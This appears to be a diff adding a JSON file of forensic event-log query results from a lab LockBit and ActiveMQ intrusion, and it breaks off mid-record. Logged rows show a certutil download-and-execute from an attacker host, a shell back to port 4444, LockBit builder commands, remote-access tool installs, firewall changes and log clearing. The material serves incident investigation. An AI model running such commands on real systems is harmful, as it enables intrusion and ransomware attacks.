@@ -1,0 +1,771 @@
+{
+ "case": "C1-lockbit-activemq",
+ "ran": "2026-12-24 16:10 UTC",
+ "queries": {
+  "also": {
+   "sha256": "487fcc0f3fc29f8f2da1700fce2b951ecf3d48b9f2d9ab55c6397a0bbf2a381a",
+   "rows": [
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 3221,
+     "TimeCreated": "2026-04-24T09:26:50.379Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7182,
+     "Shows": "EC2AMAZ-I41BETP\\Administrator: certutil  -urlcache -split -f \"https://download.anydesk.com/AnyDesk.exe\" C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\anydesk.exe"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 3154,
+     "TimeCreated": "2026-04-24T09:32:44.495Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7220,
+     "Shows": "EC2AMAZ-I41BETP\\Administrator: powershell  -Command \"Invoke-WebRequest -Uri 'https://download.anydesk.com/AnyDesk.exe' -OutFile 'C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\anydesk.exe'\""
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 3097,
+     "TimeCreated": "2026-04-24T09:35:36.434Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7262,
+     "Shows": "EC2AMAZ-I41BETP\\Administrator: \"C:\\Program Files (x86)\\AnyDesk\\AnyDesk.exe\"  --set-password <password removed>"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2778,
+     "TimeCreated": "2026-04-24T10:02:51.441Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7442,
+     "Shows": "NT AUTHORITY\\SYSTEM: net  user"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2767,
+     "TimeCreated": "2026-04-24T10:03:38.540Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7450,
+     "Shows": "NT AUTHORITY\\SYSTEM: netstat  -t"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2763,
+     "TimeCreated": "2026-04-24T10:03:44.573Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7454,
+     "Shows": "NT AUTHORITY\\SYSTEM: net  view"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2741,
+     "TimeCreated": "2026-04-24T10:05:41.994Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7465,
+     "Shows": "NT AUTHORITY\\SYSTEM: powershell  -Command \"Invoke-WebRequest -Uri 'https://www.advanced-ip-scanner.com/download/' -OutFile 'C:\\Windows\\TEMP\\advanced_ip_scanner.exe'\""
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2739,
+     "TimeCreated": "2026-04-24T10:05:42.593Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 11,
+     "EventRecordID": 7467,
+     "Shows": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe wrote C:\\Windows\\Temp\\advanced_ip_scanner.exe"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2702,
+     "TimeCreated": "2026-04-24T10:08:55.705Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7484,
+     "Shows": "NT AUTHORITY\\SYSTEM: powershell  -Command \"Invoke-WebRequest -Uri 'https://download.radmin.com/download/files/Radmin_3.5.2.1_EN.zip' -OutFile 'C:\\Windows\\TEMP\\Radmin_3.5.2.1_EN.zip'\""
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2670,
+     "TimeCreated": "2026-04-24T10:11:32.980Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7502,
+     "Shows": "NT AUTHORITY\\SYSTEM: msiexec  /i \"C:\\Windows\\TEMP\\Radmin\\Radmin_Server_3.5.2.1_EN.msi\" /quiet /norestart"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2616,
+     "TimeCreated": "2026-04-24T10:11:33.955Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7556,
+     "Shows": "NT AUTHORITY\\SYSTEM: netsh advfirewall firewall add rule name=\"Radmin Server 3\" dir=in action=allow program=\"C:\\Windows\\SysWOW64\\rserver30\\rserver3.exe\" enable=yes profile=any"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2601,
+     "TimeCreated": "2026-04-24T10:11:50.667Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7570,
+     "Shows": "NT AUTHORITY\\SYSTEM: msiexec  /i \"C:\\Windows\\TEMP\\Radmin\\Radmin_Server_3.5.2.1_EN.msi\" /quiet /norestart"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2582,
+     "TimeCreated": "2026-04-24T10:11:57.147Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7585,
+     "Shows": "NT AUTHORITY\\SYSTEM: netsh advfirewall firewall add rule name=\"Radmin Server 3\" dir=in action=allow program=\"C:\\Windows\\SysWOW64\\rserver30\\rserver3.exe\" enable=yes profile=any"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2444,
+     "TimeCreated": "2026-04-24T10:25:28.078Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7657,
+     "Shows": "NT AUTHORITY\\SYSTEM: certutil  -urlcache -split -f \"https://github.com/git-for-windows/git/releases/download/v2.44.0.windows.1/Git-2.44.0-64-bit.exe\" C:\\Windows\\TEMP\\git_installer.exe"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2314,
+     "TimeCreated": "2026-04-24T10:30:08.789Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7762,
+     "Shows": "NT AUTHORITY\\SYSTEM: keygen  -path Build -pubkey pub.key -privkey priv.key"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2313,
+     "TimeCreated": "2026-04-24T10:30:08.888Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7763,
+     "Shows": "NT AUTHORITY\\SYSTEM: builder  -type dec -privkey Build\\priv.key -config config.json -ofile Build\\LB3Decryptor.exe"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2311,
+     "TimeCreated": "2026-04-24T10:30:08.909Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7765,
+     "Shows": "NT AUTHORITY\\SYSTEM: builder  -type enc -exe -pubkey Build\\pub.key -config config.json -ofile Build\\LB3.exe"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2309,
+     "TimeCreated": "2026-04-24T10:30:08.924Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7767,
+     "Shows": "NT AUTHORITY\\SYSTEM: builder  -type enc -exe -pass -pubkey Build\\pub.key -config config.json -ofile Build\\LB3_pass.exe"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2307,
+     "TimeCreated": "2026-04-24T10:30:08.942Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7769,
+     "Shows": "NT AUTHORITY\\SYSTEM: builder  -type enc -dll -pubkey Build\\pub.key -config config.json -ofile Build\\LB3_Rundll32.dll"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2305,
+     "TimeCreated": "2026-04-24T10:30:08.958Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7771,
+     "Shows": "NT AUTHORITY\\SYSTEM: builder  -type enc -dll -pass -pubkey Build\\pub.key -config config.json -ofile Build\\LB3_Rundll32_pass.dll"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2303,
+     "TimeCreated": "2026-04-24T10:30:08.975Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7773,
+     "Shows": "NT AUTHORITY\\SYSTEM: builder  -type enc -ref -pubkey Build\\pub.key -config config.json -ofile Build\\LB3_ReflectiveDll_DllMain.dll"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2296,
+     "TimeCreated": "2026-04-24T10:30:45.351Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7780,
+     "Shows": "NT AUTHORITY\\SYSTEM: ipconfig"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2292,
+     "TimeCreated": "2026-04-24T10:30:53.716Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 3,
+     "EventRecordID": 7781,
+     "Shows": "10.0.1.10 -> 10.0.2.12:3389"
+    }
+   ]
+  },
+  "dc-logons": {
+   "sha256": "f5ee89e1820107858dc30bee71b4384ff893be47c668aac59085471f8b740e48",
+   "rows": [
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 110,
+     "TimeCreated": "2026-04-24T10:32:11.388Z",
+     "Computer": "EC2AMAZ-TLJH2O4.attackrange.local",
+     "EventID": 4771,
+     "EventRecordID": 328992,
+     "Shows": "Kerberos sign-in failed: Administrator from ::ffff:10.0.2.12, status 0x18"
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 98,
+     "TimeCreated": "2026-04-24T10:32:12.016Z",
+     "Computer": "EC2AMAZ-TLJH2O4.attackrange.local",
+     "EventID": 4771,
+     "EventRecordID": 328994,
+     "Shows": "Kerberos sign-in failed: Administrator from ::ffff:10.0.2.12, status 0x18"
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 97,
+     "TimeCreated": "2026-04-24T10:32:12.036Z",
+     "Computer": "EC2AMAZ-TLJH2O4.attackrange.local",
+     "EventID": 4771,
+     "EventRecordID": 328995,
+     "Shows": "Kerberos sign-in failed: Administrator from ::ffff:10.0.2.12, status 0x18"
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 96,
+     "TimeCreated": "2026-04-24T10:32:12.055Z",
+     "Computer": "EC2AMAZ-TLJH2O4.attackrange.local",
+     "EventID": 4771,
+     "EventRecordID": 328996,
+     "Shows": "Kerberos sign-in failed: Administrator from ::ffff:10.0.2.12, status 0x18"
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 95,
+     "TimeCreated": "2026-04-24T10:32:12.075Z",
+     "Computer": "EC2AMAZ-TLJH2O4.attackrange.local",
+     "EventID": 4771,
+     "EventRecordID": 328997,
+     "Shows": "Kerberos sign-in failed: Administrator from ::ffff:10.0.2.12, status 0x18"
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 93,
+     "TimeCreated": "2026-04-24T10:32:30.608Z",
+     "Computer": "EC2AMAZ-TLJH2O4.attackrange.local",
+     "EventID": 4776,
+     "EventRecordID": 328998,
+     "Shows": "NTLM password check: Administrator from EC2AMAZ-I41BETP, status 0x0"
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 91,
+     "TimeCreated": "2026-04-24T10:32:30.611Z",
+     "Computer": "EC2AMAZ-TLJH2O4.attackrange.local",
+     "EventID": 4624,
+     "EventRecordID": 329000,
+     "Shows": "logon, type 3 NTLM: ATTACKRANGE\\Administrator from 10.0.2.12, status "
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 90,
+     "TimeCreated": "2026-04-24T10:32:30.625Z",
+     "Computer": "EC2AMAZ-TLJH2O4.attackrange.local",
+     "EventID": 4776,
+     "EventRecordID": 329001,
+     "Shows": "NTLM password check: Administrator from EC2AMAZ-I41BETP, status 0x0"
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 88,
+     "TimeCreated": "2026-04-24T10:32:30.625Z",
+     "Computer": "EC2AMAZ-TLJH2O4.attackrange.local",
+     "EventID": 4624,
+     "EventRecordID": 329003,
+     "Shows": "logon, type 3 NTLM: ATTACKRANGE\\Administrator from 10.0.2.12, status "
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 86,
+     "TimeCreated": "2026-04-24T10:32:30.720Z",
+     "Computer": "EC2AMAZ-TLJH2O4.attackrange.local",
+     "EventID": 4776,
+     "EventRecordID": 329005,
+     "Shows": "NTLM password check: Administrator from EC2AMAZ-I41BETP, status 0x0"
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 84,
+     "TimeCreated": "2026-04-24T10:32:30.720Z",
+     "Computer": "EC2AMAZ-TLJH2O4.attackrange.local",
+     "EventID": 4624,
+     "EventRecordID": 329007,
+     "Shows": "logon, type 3 NTLM: ATTACKRANGE\\Administrator from 10.0.2.12, status "
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 82,
+     "TimeCreated": "2026-04-24T10:32:30.828Z",
+     "Computer": "EC2AMAZ-TLJH2O4.attackrange.local",
+     "EventID": 4776,
+     "EventRecordID": 329009,
+     "Shows": "NTLM password check: Administrator from EC2AMAZ-I41BETP, status 0x0"
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventIndex": 80,
+     "TimeCreated": "2026-04-24T10:32:30.829Z",
+     "Computer": "EC2AMAZ-TLJH2O4.attackrange.local",
+     "EventID": 4624,
+     "EventRecordID": 329011,
+     "Shows": "logon, type 3 NTLM: ATTACKRANGE\\Administrator from 10.0.2.12, status "
+    }
+   ]
+  },
+  "event-types": {
+   "sha256": "a1f9c17e6a53a74cba290485d1505a2aca89849b20d7aae3b02063a4b04d42fa",
+   "rows": [
+    {
+     "FileId": "55555312391cf49c",
+     "EventID": 1102,
+     "Events": 2
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "EventID": 4688,
+     "Events": 6257
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventID": 1,
+     "Events": 4044
+    }
+   ]
+  },
+  "files": {
+   "sha256": "e11b48f84c458fdc103773c455f0f0298be431f69074cd5e2c0812db1054e485",
+   "rows": [
+    {
+     "FileId": "405c2a15b183abd9",
+     "Events": 43105,
+     "First": "2026-04-24T06:09:08.544Z",
+     "Last": "2026-04-24T10:32:13.794Z",
+     "OddDates": 0,
+     "BitsEvents": 0
+    },
+    {
+     "FileId": "55555312391cf49c",
+     "Events": 16946,
+     "First": "2026-04-24T01:03:00.230Z",
+     "Last": "2026-04-24T10:36:59.173Z",
+     "OddDates": 0,
+     "BitsEvents": 0
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "Events": 13462,
+     "First": "2026-04-24T06:29:08.800Z",
+     "Last": "2026-04-24T10:34:55.517Z",
+     "OddDates": 0,
+     "BitsEvents": 0
+    }
+   ]
+  },
+  "first-malicious": {
+   "sha256": "745f32df33a0700aa1af2fd07f9e0bc789cb9c199cd9068a37c851db5c480634",
+   "rows": [
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 3305,
+     "TimeCreated": "2026-04-24T09:19:51.023Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 3,
+     "EventRecordID": 7133,
+     "Shows": "C:\\Program Files\\Java\\jdk-26.0.1\\bin\\java.exe 10.0.2.13 -> 10.0.2.12:61616"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 3297,
+     "TimeCreated": "2026-04-24T09:20:02.305Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 3,
+     "EventRecordID": 7138,
+     "Shows": "C:\\Program Files\\Java\\jdk-26.0.1\\bin\\java.exe 10.0.2.13 -> 10.0.2.12:61616"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 3296,
+     "TimeCreated": "2026-04-24T09:20:02.305Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 3,
+     "EventRecordID": 7139,
+     "Shows": "C:\\Program Files\\Java\\jdk-26.0.1\\bin\\java.exe 10.0.2.13 -> 10.0.2.12:61616"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 3295,
+     "TimeCreated": "2026-04-24T09:20:02.305Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 3,
+     "EventRecordID": 7140,
+     "Shows": "C:\\Program Files\\Java\\jdk-26.0.1\\bin\\java.exe 10.0.2.12 -> 10.0.2.13:8080"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 3294,
+     "TimeCreated": "2026-04-24T09:20:02.305Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 3,
+     "EventRecordID": 7141,
+     "Shows": "C:\\Program Files\\Java\\jdk-26.0.1\\bin\\java.exe 10.0.2.12 -> 10.0.2.13:8080"
+    }
+   ]
+  },
+  "L1": {
+   "sha256": "b431ed12e9642874234b56f24a76c2b757c3bde203adfcced461f86e3d7fb9af",
+   "rows": [
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 3301,
+     "TimeCreated": "2026-04-24T09:20:01.348Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7134,
+     "Shows": "C:\\Program Files\\Java\\jdk-26.0.1\\bin\\java.exe started: cmd.exe /c \"certutil -urlcache -f http://10.0.2.13:8080/2aXLOl2E_xIIBzjdZCjVVQ %%TEMP%%\\qSwUwejx.exe & start /B %%TEMP%%\\qSwUwejx.exe\" (folder: C:\\Users\\Administrator\\Downloads\\apache-activemq-5.18.1-bin\\apache-activemq-5.18.1\\)"
+    }
+   ]
+  },
+  "L10": {
+   "sha256": "58f7b7284dedb35fe1061eadd3b18ced31c2590b62590bfcaf169ba0418faec5",
+   "rows": []
+  },
+  "L11": {
+   "sha256": "1d807829eb52ad726659cb766c620a3e20bbc4f07e94ddc4f177482e3ee9d74d",
+   "rows": [
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2259,
+     "TimeCreated": "2026-04-24T10:31:57.150Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7807,
+     "Shows": "C:\\Windows\\explorer.exe started as EC2AMAZ-I41BETP\\Administrator: \"C:\\Intel\\Build\\LB3_pass.exe\""
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2250,
+     "TimeCreated": "2026-04-24T10:32:10.164Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7816,
+     "Shows": "C:\\Windows\\explorer.exe started as EC2AMAZ-I41BETP\\Administrator: \"C:\\Intel\\Build\\LB3.exe\""
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2241,
+     "TimeCreated": "2026-04-24T10:32:12.186Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 11,
+     "EventRecordID": 7825,
+     "Shows": "C:\\Intel\\Build\\LB3.exe wrote C:\\Users\\Administrator\\Downloads\\7duXYi3SC.README.txt"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 999,
+     "TimeCreated": "2026-04-24T10:32:33.555Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 9067,
+     "Shows": "C:\\Windows\\explorer.exe started as EC2AMAZ-I41BETP\\Administrator: \"C:\\Windows\\system32\\NOTEPAD.EXE\" C:\\Users\\Administrator\\Desktop\\7duXYi3SC.README.txt"
+    }
+   ]
+  },
+  "L2": {
+   "sha256": "38f34ce322921724fe40bc3a16874fbda9bea457cfcb2149229e490690304ecc",
+   "rows": [
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 3298,
+     "TimeCreated": "2026-04-24T09:20:01.931Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7137,
+     "Shows": "C:\\Windows\\System32\\cmd.exe started as EC2AMAZ-I41BETP\\Administrator: C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\qSwUwejx.exe"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 3291,
+     "TimeCreated": "2026-04-24T09:20:03.309Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 3,
+     "EventRecordID": 7144,
+     "Shows": "C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\qSwUwejx.exe -> 10.0.2.13:4444"
+    }
+   ]
+  },
+  "L3": {
+   "sha256": "a065eae349304ed019eb1634f9aa4ff320a4c277fb12c72036b2e693db6560e9",
+   "rows": [
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2951,
+     "TimeCreated": "2026-04-24T09:49:09.651Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 13,
+     "EventRecordID": 7336,
+     "Shows": "HKLM\\System\\CurrentControlSet\\Services\\kwayzc\\Start = DWORD (0x00000003)"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2950,
+     "TimeCreated": "2026-04-24T09:49:09.651Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 13,
+     "EventRecordID": 7337,
+     "Shows": "HKLM\\System\\CurrentControlSet\\Services\\kwayzc\\ImagePath = cmd.exe /c echo kwayzc > \\\\.\\pipe\\kwayzc"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2949,
+     "TimeCreated": "2026-04-24T09:49:09.654Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7338,
+     "Shows": "C:\\Windows\\System32\\services.exe started as NT AUTHORITY\\SYSTEM: cmd.exe /c echo kwayzc > \\\\.\\pipe\\kwayzc"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2948,
+     "TimeCreated": "2026-04-24T09:49:09.700Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 13,
+     "EventRecordID": 7339,
+     "Shows": "HKLM\\System\\CurrentControlSet\\Services\\kwayzc\\Start = DWORD (0x00000004)"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2907,
+     "TimeCreated": "2026-04-24T09:53:22.978Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7360,
+     "Shows": "- started as NT AUTHORITY\\SYSTEM: C:\\Windows\\system32\\cmd.exe ege"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2895,
+     "TimeCreated": "2026-04-24T09:54:33.667Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7367,
+     "Shows": "C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\qSwUwejx.exe started as NT AUTHORITY\\SYSTEM: C:\\Windows\\system32\\cmd.exe s"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2781,
+     "TimeCreated": "2026-04-24T10:02:47.360Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7441,
+     "Shows": "C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\qSwUwejx.exe started as NT AUTHORITY\\SYSTEM: C:\\Windows\\system32\\cmd.exe exe"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2465,
+     "TimeCreated": "2026-04-24T10:23:07.520Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7646,
+     "Shows": "C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\qSwUwejx.exe started as NT AUTHORITY\\SYSTEM: C:\\Windows\\system32\\cmd.exe"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2325,
+     "TimeCreated": "2026-04-24T10:29:06.994Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7756,
+     "Shows": "C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\qSwUwejx.exe started as NT AUTHORITY\\SYSTEM: C:\\Windows\\system32\\cmd.exe Wind"
+    }
+   ]
+  },
+  "L4": {
+   "sha256": "cb36568294a7b1911c66525aa2141ebfbac0b27d1826fb03fefc3b30f962fa7b",
+   "rows": []
+  },
+  "L5-near": {
+   "sha256": "8d7ab51da54896edba59e645d07e0095073e864b9ab58b48511bff0bf6ba4323",
+   "rows": [
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2773,
+     "TimeCreated": "2026-04-24T10:03:11.240Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7444,
+     "Shows": "NT AUTHORITY\\SYSTEM: net  group \"Admins Domain/"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2771,
+     "TimeCreated": "2026-04-24T10:03:27.060Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7446,
+     "Shows": "NT AUTHORITY\\SYSTEM: net  group \"Admins Domain\" /domain"
+    }
+   ]
+  },
+  "L5": {
+   "sha256": "e85666aac40876a8953ac65d62f2ba1572683df9abebf285f26411a7a252dddf",
+   "rows": []
+  },
+  "L6": {
+   "sha256": "f2edc3d246824d9e0bf159448604136238559ee982698e863f046c28325df66f",
+   "rows": []
+  },
+  "L7": {
+   "sha256": "a6eb8795f7905ddeca67b95f10b54486fa0e550adabb68366ea8f6d089fbee0b",
+   "rows": [
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2869,
+     "TimeCreated": "2026-04-24T09:56:43.028Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7383,
+     "Shows": "C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\qSwUwejx.exe started: cmd.exe /c rdp.bat"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2867,
+     "TimeCreated": "2026-04-24T09:56:43.138Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7385,
+     "Shows": "C:\\Windows\\System32\\cmd.exe started: reg  add \"hklm\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\WinStations\\RDP-Tcp\" /v \"PortNumber\" /t REG_DWORD /d 3389 /f"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2864,
+     "TimeCreated": "2026-04-24T09:56:43.163Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7388,
+     "Shows": "C:\\Windows\\System32\\cmd.exe started: netsh  advfirewall firewall add rule name=\"RDP Port 3389\" profile=any protocol=TCP action=allow dir=in localport=3389"
+    }
+   ]
+  },
+  "L8": {
+   "sha256": "b73a8a27af060537c79492998818d1ddb254fdc67bdb5f04b46d2d54f3155569",
+   "rows": [
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 3144,
+     "TimeCreated": "2026-04-24T09:33:22.395Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7225,
+     "Shows": "C:\\Windows\\System32\\cmd.exe started as EC2AMAZ-I41BETP\\Administrator: anydesk.exe  --install \"C:\\Program Files (x86)\\AnyDesk\" --start-with-win --silent"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 3133,
+     "TimeCreated": "2026-04-24T09:33:23.558Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7236,
+     "Shows": "C:\\Windows\\System32\\services.exe started as NT AUTHORITY\\SYSTEM: \"C:\\Program Files (x86)\\AnyDesk\\AnyDesk.exe\" --service"
+    }
+   ]
+  },
+  "L9": {
+   "sha256": "0a4db2fa934ba80c106cf499a101c794132f7a964a6bcabcac2bc31b50c40d91",
+   "rows": [
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2845,
+     "TimeCreated": "2026-04-24T09:56:51.034Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7406,
+     "Shows": "wevtutil  cl System (from: cmd.exe /c rdp.bat)"
+    },
+    {
+     "FileId": "6fb7acc46cae3150",
+     "EventIndex": 2844,
+     "TimeCreated": "2026-04-24T09:56:51.056Z",
+     "Computer": "EC2AMAZ-I41BETP.attackrange.local",
+     "EventID": 1,
+     "EventRecordID": 7407,
